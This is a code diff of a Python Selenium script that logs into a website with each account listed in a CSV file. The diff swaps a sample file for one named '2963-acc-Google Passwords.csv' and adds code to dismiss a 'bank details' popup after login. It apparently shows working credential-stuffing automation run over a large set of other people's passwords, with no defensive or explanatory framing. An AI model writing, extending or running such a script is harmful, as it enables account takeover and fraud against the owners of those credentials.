@@ -8,7 +8,7 @@ from selenium.webdriver.support import expected_conditions as EC
 
 # Load accounts from CSV
 accounts = []
-with open("sample_cred.csv", "r") as file:
+with open("2963-acc-Google Passwords.csv", "r") as file:
     reader = csv.DictReader(file)
     for row in reader:
         accounts.append({
@@ -45,6 +45,17 @@ for index, creds in enumerate(accounts):
 
         if "Home" in driver.current_url:
             print(f"✅ Logged in: {creds['username']}")
+            
+            # Close the bank details popup if it appears
+            try:
+                close_button = WebDriverWait(driver, 1).until(
+                    EC.element_to_be_clickable((By.XPATH, "//button[@data-dismiss='modal']"))
+                )
+                close_button.click()
+                print(f"✅ Closed bank details popup for {creds['username']}")
+                time.sleep(0.3)
+            except:
+                pass
         else:
             message = driver.find_element(By.ID, "lbMessage").text.strip()
             print(f"⚠️ Login failed for {creds['username']}: {message}")
